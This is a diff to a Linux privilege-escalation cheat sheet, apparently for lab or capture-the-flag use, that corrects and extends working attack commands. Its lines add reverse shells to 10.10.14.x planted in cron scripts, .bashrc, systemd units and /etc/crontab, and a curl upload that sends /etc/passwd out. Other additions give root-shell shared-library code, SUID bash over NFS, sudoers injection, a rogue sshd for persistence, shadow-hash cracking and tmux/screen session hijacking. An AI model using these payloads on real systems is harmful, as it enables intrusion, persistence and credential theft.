@@ -44,8 +44,9 @@ chmod +x /tmp/linpeas.sh && /tmp/linpeas.sh | tee /tmp/out.txt
 >
 > # Target — download a tool
 > wget http://10.10.14.x:8001/linpeas.sh -O /tmp/linpeas.sh
-> # Target — push loot back (multipart POST, no extra script)
-> curl -X POST http://10.10.14.x:8001/ -F "file=@/etc/passwd"
+> # Target — push loot back: POST to /upload with a `file` part AND the required `path` field
+> # (the save directory on your side — use the dir you served with -d). Read from updog's source.
+> curl -X POST http://10.10.14.x:8001/upload -F "file=@/etc/passwd" -F "path=/tmp/loot"
 > ```
 
 ---
@@ -87,8 +88,11 @@ ssh -i id_key victim@<target>
 >   ```bash
 >   ssh-keygen -t ed25519 -f /tmp/hk -N ''            # a host key you own
 >   /usr/sbin/sshd -p 2222 -h /tmp/hk \
->     -o "PidFile /tmp/sshd.pid" -o "AuthorizedKeysFile /tmp/ak" -o "UsePAM no"
+>     -o "PidFile /tmp/sshd.pid" -o "AuthorizedKeysFile /tmp/ak" -o "UsePAM no" -o "StrictModes no"
 >   #  put your PUBLIC key in /tmp/ak, then:  ssh -i id_key -p 2222 victim@<target>
+>   #  StrictModes no is REQUIRED with a key file under /tmp: without it sshd logs
+>   #  "Authentication refused: bad ownership or modes for directory /tmp" (world-writable).
+>   #  Verified on OpenSSH 10.5 as a normal user on localhost (fails without it, logs in with it).
 >   #  (tunnel 2222 out first if the host firewall blocks it)
 >   ```
 >   Doubles as persistence. If `sshd` isn't installed at all, skip this — keep the reverse shell plus another persistence method.
@@ -271,6 +275,7 @@ If `env_keep += LD_PRELOAD` is in sudoers:
 #include <stdio.h>
 #include <sys/types.h>
 #include <stdlib.h>
+#include <unistd.h>   // setuid/setgid — without it GCC 14+ refuses to compile (implicit declaration = error)
 
 void _init() {
     unsetenv("LD_PRELOAD");
@@ -321,8 +326,9 @@ cp /tmp/passwd.bak /etc/passwd
 # find
 find . -exec /bin/bash -p \; -quit
 
-# vim / vi
-vim -c ':py import os; os.execl("/bin/bash", "bash", "-p")'
+# vim / vi — needs a vim built with Python (+python3 in `vim --version`; Kali's default vim
+# has neither). Without it, look for vim.nox/vim.gtk3 or another editor.
+vim -c ':py3 import os; os.execl("/bin/sh", "sh", "-pc", "reset; exec sh -p")'
 
 # nmap
 nmap --interactive   # !bash
@@ -377,7 +383,8 @@ getcap -r / 2>/dev/null
 | `cap_setgid+ep` | Set GID to 0 |
 | `cap_net_raw+ep` | Sniff traffic, raw sockets |
 | `cap_sys_admin+ep` | Near-root — mount, namespace, etc. |
-| `cap_dac_override+ep` | Bypass file permission checks |
+| `cap_dac_override+ep` | Bypass file permission checks (read AND write) |
+| `cap_dac_read_search+ep` | Read any file / traverse any dir → `/etc/shadow`, root's SSH keys (e.g. `tar` with it: `tar cf - /etc/shadow \| tar xf - -O`) |
 | `cap_chown+ep` | Change ownership of any file |
 
 ### Exploiting cap_setuid
@@ -428,17 +435,17 @@ cat /var/spool/cron/crontabs/root   # Root's crontab (if readable)
 ls -la /path/to/script.sh
 
 # If writable, append a reverse shell
-echo 'bash -i >& /dev/tcp/10.10.14.x/4444 0>&1' >> /path/to/script.sh
+echo 'bash -i >& /dev/tcp/10.10.14.x/9001 0>&1' >> /path/to/script.sh
 
 # Or replace entirely
 cat > /path/to/script.sh << 'EOF'
 #!/bin/bash
-bash -i >& /dev/tcp/10.10.14.x/4444 0>&1
+bash -i >& /dev/tcp/10.10.14.x/9001 0>&1
 EOF
 ```
 
 > [!warning] **`/dev/tcp/host/port` is a bash-ism — `sh`/dash can't parse it, and cron uses `/bin/sh`.**
-> `>& /dev/tcp/...` is parsed by *whatever shell reads the line* — and cron's default shell is `/bin/sh` (**dash** on Debian/Ubuntu). So `* * * * * bash -i >& /dev/tcp/...` fails **silently**: dash sees the `>&` first and tries to open `/dev/tcp/...` as a literal file, and in a cron context there's no terminal to show the error. Same trap for any `#!/bin/sh` script and any scheduler/`--command` field (custom sudo-able cron tools, `at`).
+> `>& /dev/tcp/...` is parsed by *whatever shell reads the line* — and cron's default shell is `/bin/sh` (**dash** on Debian/Ubuntu). So `* * * * * bash -i >& /dev/tcp/...` fails **silently**: dash rejects the line with `Syntax error: Bad fd number` (verified) before running anything, and in a cron context there's no terminal to show the error. Same trap for any `#!/bin/sh` script and any scheduler/`--command` field (custom sudo-able cron tools, `at`).
 > **Fix — wrap it so bash parses its own redirection:**
 > ```bash
 > * * * * * root bash -c 'bash -i >& /dev/tcp/10.10.15.212/9002 0>&1'
@@ -544,6 +551,9 @@ cat /etc/shadow
 # Copy root hash:
 hashcat -m 1800 '$6$...' /usr/share/wordlists/rockyou.txt   # sha512crypt
 hashcat -m 500  '$1$...' /usr/share/wordlists/rockyou.txt   # md5crypt
+# $y$... = yescrypt — the DEFAULT on Debian 11+/Ubuntu 22.04+/Kali. hashcat has no yescrypt mode;
+# john's `crypt` format hands it to the system's libcrypt (slow, but it works):
+john --format=crypt --wordlist=/usr/share/wordlists/rockyou.txt shadow.txt
 ```
 
 ### /etc/sudoers
@@ -554,6 +564,8 @@ If writable:
 echo "$(whoami) ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers
 sudo bash
 ```
+
+> [!warning] A syntax error in `/etc/sudoers` disables sudo for **everyone**, you included. Prefer a new file in a writable `/etc/sudoers.d/`, and check the result with `visudo -c -f <file>` if you can run it.
 
 ### Who owns / who can write — enumeration
 
@@ -605,9 +617,13 @@ On attacker (as root):
 mkdir /mnt/target_nfs
 mount -t nfs <target_ip>:/share /mnt/target_nfs
 
-# Create SUID bash
-cp /bin/bash /mnt/target_nfs/rootbash
-chmod +s /mnt/target_nfs/rootbash
+# Create SUID bash — copy the TARGET's bash onto the share first (from your foothold), then
+# chown/chmod it as root from the attacker. Your Kali bash is linked against a newer glibc and
+# usually won't even run on the target ("GLIBC_2.xx not found").
+#   target:   cp /bin/bash /share/rootbash
+#   attacker:
+chown root:root /mnt/target_nfs/rootbash
+chmod 4755 /mnt/target_nfs/rootbash
 
 # On target — execute
 /share/rootbash -p          # root shell
@@ -643,13 +659,16 @@ export PATH=/tmp/hijack:$PATH
 
 ## Shared Library Hijacking
 
-### LD_PRELOAD (if set in environment and allowed)
+### LD_PRELOAD (only via sudo env_keep — not against SUID binaries)
+
+> [!warning] **The dynamic loader ignores this for SUID/SGID binaries.** In secure-execution mode, ld.so ignores `LD_PRELOAD` entries containing a slash, as well as `LD_LIBRARY_PATH` and `LD_AUDIT` (all from `man ld.so`). `LD_PRELOAD=/tmp/x.so <suid_binary>` therefore runs the binary normally. The working case is **sudo** with `env_keep+=LD_PRELOAD` (see *Sudo Exploitation*): sudo runs the command as root *without* secure-exec, so the variable is honoured.
 
 ```c
 // preload.c
 #include <stdio.h>
 #include <sys/types.h>
 #include <stdlib.h>
+#include <unistd.h>
 void _init() {
     unsetenv("LD_PRELOAD");
     setgid(0);
@@ -660,28 +679,30 @@ void _init() {
 
 ```bash
 gcc -fPIC -shared -nostartfiles -o /tmp/preload.so preload.c
-LD_PRELOAD=/tmp/preload.so <suid_or_sudo_binary>
+sudo LD_PRELOAD=/tmp/preload.so <allowed_sudo_command>    # needs env_keep+=LD_PRELOAD in sudoers
 ```
 
-### LD_LIBRARY_PATH (if binary uses relative library path)
+### RPATH / RUNPATH (the SUID-safe variant)
+
+`LD_LIBRARY_PATH` is ignored for SUID binaries, but a **RPATH/RUNPATH baked into the binary** is trusted. If it points at a directory you can write (or a relative path like `$ORIGIN/../lib` you can reach), a library you plant there loads as root:
 
 ```bash
-# Find library calls
-ldd /path/to/binary
-# If any library is in a writable directory, create a malicious version
-
-# Or if binary loads from current directory
-readelf -d /path/to/binary | grep -i rpath
+readelf -d /path/to/suid_binary | grep -iE 'rpath|runpath'   # e.g. RUNPATH [/opt/app/lib]
+ldd /path/to/suid_binary                                      # which libs, resolved where
+ls -ld /opt/app/lib                                           # writable by you? → plant lib<name>.so there
+# (LD_LIBRARY_PATH itself only helps against a NON-setuid root process whose env you control,
+#  or via sudo with env_keep+=LD_LIBRARY_PATH)
 ```
 
 ### LD_AUDIT (LD_PRELOAD Alternative)
 
-`LD_AUDIT` loads a shared library to audit dynamic linker events. Many `sudoers` configs strip `LD_PRELOAD` but forget `LD_AUDIT`. Same code, different variable.
+`LD_AUDIT` loads a shared library to audit dynamic-linker events. It runs earlier than `LD_PRELOAD` (from `la_version()`), but it is **not** a sudo bypass. sudo's built-in blocklist strips every `LD_*` variable (`initial_badenv_table` in sudoers `env.c`) unless sudoers explicitly lists it in `env_keep`. ld.so also ignores it for SUID binaries. Use it when `env_keep` names `LD_AUDIT` specifically, or against a non-setuid root process whose environment you control.
 
 ```c
 // audit.c — same technique as LD_PRELOAD but uses la_version() entry point
 #include <stdio.h>
 #include <stdlib.h>
+#include <unistd.h>
 unsigned int la_version(unsigned int v) {
     unsetenv("LD_AUDIT");
     setuid(0); setgid(0);
@@ -695,7 +716,7 @@ gcc -fPIC -shared -o /tmp/audit.so audit.c
 sudo LD_AUDIT=/tmp/audit.so <allowed_sudo_command>
 ```
 
-> [!tip] If sudoers has `env_keep += LD_PRELOAD` missing but `env_reset` isn't stripping all vars, try `LD_AUDIT`. Also worth trying if `LD_PRELOAD` is explicitly listed in `env_delete`.
+> [!tip] Read the actual `env_keep` list from `sudo -l` (the `env_keep+=` lines). Whatever `LD_*` / `PYTHONPATH` / `PERL5LIB` variable it names is the one to abuse.
 
 ### Writable /etc/ld.so.conf.d/
 
@@ -703,8 +724,10 @@ sudo LD_AUDIT=/tmp/audit.so <allowed_sudo_command>
 ls -la /etc/ld.so.conf.d/
 # If writable, add a path where you control a library:
 echo "/tmp/libs" >> /etc/ld.so.conf.d/evil.conf
-ldconfig
-# Place malicious .so in /tmp/libs/ with same name as a library the SUID binary uses
+# Place the .so in /tmp/libs/ with the same name as a library the SUID binary uses.
+# You can't run ldconfig yourself ("Can't create temporary cache file /etc/ld.so.cache~:
+# Permission denied", verified). The new path only takes effect when ROOT next runs ldconfig
+# (package installs/upgrades do), or immediately for the conf if a root job calls it.
 ```
 
 ---
@@ -724,7 +747,7 @@ systemctl list-timers --all
 # If you can write to a service file — replace ExecStart
 cat /etc/systemd/system/vulnerable.service
 # Edit ExecStart line:
-ExecStart=/bin/bash -c 'bash -i >& /dev/tcp/10.10.14.x/4444 0>&1'
+ExecStart=/bin/bash -c 'bash -i >& /dev/tcp/10.10.14.x/9001 0>&1'
 
 # Or create a new service if /etc/systemd/system is writable:
 cat > /etc/systemd/system/evil.service << 'EOF'
@@ -761,12 +784,13 @@ SUBSYSTEM=="net", RUN+="/bin/bash -c 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/
 EOF
 
 # Trigger the rule — udev fires on device events
-# Method 1: trigger manually (may require sudo)
-udevadm trigger
+# Method 1: trigger manually — needs root (writes to /sys/.../uevent); only useful via sudo
+sudo udevadm trigger
 
 # Method 2: wait for a hardware event (network interface up/down, USB plug)
-# Method 3: use ip link to bounce a network interface (if allowed):
-ip link set eth0 down && ip link set eth0 up
+# Method 3: bounce a network interface — needs CAP_NET_ADMIN (root/sudo), so again only via sudo:
+sudo ip link set eth0 down && sudo ip link set eth0 up
+# Realistic unprivileged path: wait for a real event (DHCP renew, USB, VM hot-plug, reboot)
 
 # After rule fires:
 /tmp/rootbash -p
@@ -918,7 +942,7 @@ find / \( -iname '*.kdbx' -o -iname 'WinSCP.ini' -o -iname 'confCons.xml' \
 ```bash
 grep -rn "password\|passwd\|secret\|api_key\|token" /home /var/www /opt /etc 2>/dev/null
 grep -rn "PASS\|PASSWORD" /etc/environment /etc/profile.d/ 2>/dev/null
-cat /proc/*/environ 2>/dev/null | tr '\0' '\n' | grep -i pass
+cat /proc/*/environ 2>/dev/null | tr '\0' '\n' | grep -i pass     # only YOUR processes: each environ file is mode 0400, owned by the process's user
 printenv                    # Current environment variables
 ```
 
@@ -930,7 +954,7 @@ printenv                    # Current environment variables
 # Check if writable for another user's home
 ls -la /home/otheruser/.bashrc
 # If so, add reverse shell — fires when that user logs in
-echo 'bash -i >& /dev/tcp/10.10.14.x/4444 0>&1' >> /home/otheruser/.bashrc
+echo 'bash -i >& /dev/tcp/10.10.14.x/9001 0>&1' >> /home/otheruser/.bashrc
 ```
 
 ---
@@ -993,9 +1017,12 @@ git clone https://github.com/kh4sh3i/CVE-2025-32463
 sudo --version | head -1        # 1.9.14 through 1.9.17 → vulnerable
 
 # --- nf_tables (CVE-2024-1086) — also CISA KEV, seen in ransomware ---
-# Needs unprivileged user namespaces enabled:
-cat /proc/sys/kernel/unprivileged_userns_clone   # 1 = exploitable path open
-sysctl kernel.unprivileged_userns_clone
+# Needs unprivileged user namespaces:
+cat /proc/sys/kernel/unprivileged_userns_clone   # Debian/Ubuntu-only sysctl: 1 = allowed
+cat /proc/sys/user/max_user_namespaces           # everywhere: 0 = disabled
+# Ubuntu 23.10+/24.04 restricts unprivileged userns through AppArmor:
+cat /proc/sys/kernel/apparmor_restrict_unprivileged_userns   # 1 = blocked for unconfined binaries
+unshare -Ur id                                   # the real test: uid=0 inside = path open
 # PoC: https://github.com/Notselwyn/CVE-2024-1086
 
 # --- Looney Tunables (CVE-2023-4911) ---
@@ -1003,7 +1030,8 @@ sysctl kernel.unprivileged_userns_clone
 ldd --version | head -1          # glibc 2.34–2.38 → candidate
 # PoC: https://github.com/leesh3288/CVE-2023-4911
 
-# --- PwnKit (CVE-2021-4034) — any Linux with Polkit, regardless of kernel ---
+# --- PwnKit (CVE-2021-4034) — any Linux with an unpatched polkit, regardless of kernel ---
+# Patched by every distro in Jan 2022; check: pkexec --version (< 0.120 upstream) / distro package date
 git clone https://github.com/ly4k/PwnKit
 cd PwnKit && make
 ./PwnKit
@@ -1062,10 +1090,12 @@ id                                   # are you in that group?
 
 | Socket mode | Owner/group | Exploitable? |
 |---|---|---|
-| `srw-rw-rw-` | root:root | ✅ world-writable — attach directly |
-| `srw-rw----` | root:`<group>` | ✅ **if `id` shows you in `<group>`** |
+| `srw-rw-rw-` | root:root | ✅ on tmux **< 3.3**; on 3.3+ only if the owner also ran `server-access -a <you>` |
+| `srw-rw----` | root:`<group>` | ✅ same rule — group rw **and** (tmux ≥3.3) a `server-access` grant |
 | `srw-rw----` | root:root | ❌ need to be root already |
 | `srwx------` | root:root | ❌ default-safe |
+
+> [!warning] **Two gates, not one.** (1) **Path:** default sockets live in `/tmp/tmux-<UID>/`, which tmux creates mode `0700`, so you can't even reach another user's *default* socket. Hijackable sessions are almost always custom `-S` paths. (2) **tmux ≥ 3.3 checks the peer's UID:** only the server owner and root may connect unless the owner granted access with `server-access -a <user>` (per `man tmux`, tmux 3.7c here). A world-writable socket on a modern tmux refuses you. Check the version (`tmux -V` on the box, or the binary's mtime) and look for `server-access` in the owner's `~/.tmux.conf` or scrollback.
 
 ### 3. Recon the scrollback first (passive — do this before attaching)
 
@@ -1123,6 +1153,8 @@ ls -la /run/screen/            # or /var/run/screen/S-<user>/
 # Attach (-x = multi-attach to an already-attached session, -r = reattach detached)
 screen -r <pid>.<session>
 screen -x root/<session>
+# Cross-user attach (-x user/session) only works if screen is SUID-root AND the owner enabled
+# `multiuser on` + `acladd <you>`. Otherwise your own UID can only reach your own sessions.
 ```
 
 > [!note] Old **setuid** `screen` builds (notably 4.5.0, CVE-2017-5618) had an arbitrary-file-write → root bug. Check `ls -la $(which screen)` for the SUID bit and `screen -v` for the version — that's a different, much more powerful bug than socket hijacking.
@@ -1180,7 +1212,7 @@ chmod +s /tmp/.rootbash
 /tmp/.rootbash -p
 
 # Root cron reverse shell — MUST wrap in `bash -c` (cron's /bin/sh=dash can't parse /dev/tcp; see Cron Jobs warning)
-echo "* * * * * root bash -c 'bash -i >& /dev/tcp/10.10.14.x/4444 0>&1'" >> /etc/crontab
+echo "* * * * * root bash -c 'bash -i >& /dev/tcp/10.10.14.x/9001 0>&1'" >> /etc/crontab
 ```
 
 ---
@@ -1200,7 +1232,7 @@ ENUMERATION
 SUDO
 [ ] sudo -l — what can you run?
 [ ] Check GTFOBins for any allowed binary
-[ ] Look for env_keep LD_PRELOAD in sudoers
+[ ] Look for env_keep+= in sudo -l (LD_PRELOAD / LD_LIBRARY_PATH / PYTHONPATH …) — sudo strips LD_* otherwise
 [ ] sudo -u#-1 if (ALL, !root) policy (CVE-2019-14287)
 [ ] sudo version: sudo --version
       < 1.9.5p2        → Baron Samedit (CVE-2021-3156)
@@ -1242,7 +1274,7 @@ HIJACKABLE SESSIONS
 [ ] ls -la /tmp/tmux-*/ — sockets owned by another UID (tmux-0 = root)
 [ ] ps aux | grep '[t]mux' — running as whom, and any -S custom socket path
 [ ] find / -type s 2>/dev/null | grep -iE 'tmux|screen'
-[ ] id — are you in the socket's group? (rw for group = attachable)
+[ ] id — are you in the socket's group? (rw for group) — AND tmux ≥3.3 needs a server-access grant
 [ ] tmux -S <socket> ls — list sessions
 [ ] tmux -S <socket> capture-pane -pt <sess> -S - | grep -iE 'pass|sudo|key'  ← PASSIVE recon first
 [ ] tmux -S <socket> attach   then   sudo -n true && sudo -i   ← ride cached sudo
@@ -1269,5 +1301,5 @@ KERNEL (last resort — can panic the host)
 ---
 
 *Created: 2026-02-27*
-*Updated: 2026-09-01*
-*Model: claude-opus-5*
+*Updated: 2026-10-11*
+*Model: claude-opus-5-5*
